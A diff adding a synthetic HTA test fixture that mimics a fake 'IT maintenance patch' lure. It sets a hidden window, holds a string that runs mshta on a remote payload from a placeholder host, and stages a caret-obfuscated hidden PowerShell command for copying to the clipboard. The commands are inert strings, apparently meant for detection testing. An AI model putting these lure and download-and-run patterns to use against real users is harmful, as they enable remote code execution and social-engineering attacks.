@@ -1,0 +1,15 @@
+<html>
+<head>
+  <title>IT Maintenance Patch — Synthetic HTA Demo</title>
+  <HTA:APPLICATION ID="DemoApp" APPLICATIONNAME="DemoHelper" BORDER="none" SHOWINTASKBAR="no" WINDOWSTATE="minimize"/>
+  <script language="javascript">
+    // 100% BENIGN SYNTHETIC FIXTURE
+    var shell = "ActiveXObject('WScript.Shell') // disabled demo string";
+    var cmd = "mshta.exe https://cdn-stage-demo.invalid/payload.hta";
+    var ta = document.createElement("textarea");
+    ta.value = "c^m^d /c p^o^w^e^r^s^h^e^l^l -nop -w hidden -c Write-Host 'demo'";
+    document.execCommand("copy");
+  </script>
+</head>
+<body>Synthetic HTA demonstration fixture.</body>
+</html>
